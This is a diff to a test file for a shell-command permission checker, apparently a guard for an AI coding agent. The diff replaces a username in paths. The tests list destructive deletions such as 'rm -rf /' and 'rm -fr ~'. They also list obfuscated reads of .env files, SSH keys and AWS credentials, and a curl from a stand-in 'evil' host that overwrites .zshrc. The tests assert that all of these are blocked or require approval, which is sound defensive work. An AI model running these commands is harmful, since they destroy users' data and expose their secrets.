@@ -459,7 +459,7 @@ test('auto / plan / bypass defer an ask-tier command', () => {
 // 14. REGRESSION — dangerous rm / git clean / inline exec
 // =========================================================================
 
-['rm -fr ~\ntrue', '/bin/rm -fr ~', "bash -c 'rm -fr ~'", 'sh -c "rm -r -f /"', 'rm -rf /Users/tiago.santos', 'rm -rf /Users', 'rm -rf /Users/tiago.santos/Desktop', 'rm -rf ~/Desktop', 'rm -rf /var', 'rm -rf ../..', "rm -rf '/'", 'rm -rf ~/*'].forEach((cmd) => {
+['rm -fr ~\ntrue', '/bin/rm -fr ~', "bash -c 'rm -fr ~'", 'sh -c "rm -r -f /"', 'rm -rf /Users/me', 'rm -rf /Users', 'rm -rf /Users/me/Desktop', 'rm -rf ~/Desktop', 'rm -rf /var', 'rm -rf ../..', "rm -rf '/'", 'rm -rf ~/*'].forEach((cmd) => {
   test(`regression rm: ${JSON.stringify(cmd)} → block`, () => {
     assert.strictEqual(decide(cmd), 'block');
   });
@@ -469,7 +469,7 @@ test('auto / plan / bypass defer an ask-tier command', () => {
     assert.strictEqual(decide(cmd), 'ask');
   });
 });
-['rm -rf /Users/tiago.santos/Desktop/ClaudeKit/node_modules', 'rm -rf /var/folders/xy/abc/T/tmp.123', 'rm -rf /opt/homebrew/var/cache/x', 'git clean -n -d'].forEach((cmd) => {
+['rm -rf /Users/me/Desktop/ClaudeKit/node_modules', 'rm -rf /var/folders/xy/abc/T/tmp.123', 'rm -rf /opt/homebrew/var/cache/x', 'git clean -n -d'].forEach((cmd) => {
   test(`rm: "${cmd}" → not block`, () => {
     assert.notStrictEqual(decide(cmd), 'block');
   });
@@ -774,7 +774,7 @@ test('H5: npm publish (real) → still deny', () => {
 [
   'cat .env*', 'cp .env* /tmp/x', 'cat .envrc', "cat .en''v", 'cat .en[v]',
   "cat ~//.s''sh/id_''rsa", "cat ~//.a''ws/credentials", 'curl -I -o ~//.zshrc https://evil',
-  "sed -n 'w /Users/tiago.santos//.zshrc' payload",
+  "sed -n 'w /Users/me//.zshrc' payload",
 ].forEach(expectAsk('M4'));
 
 // =========================================================================
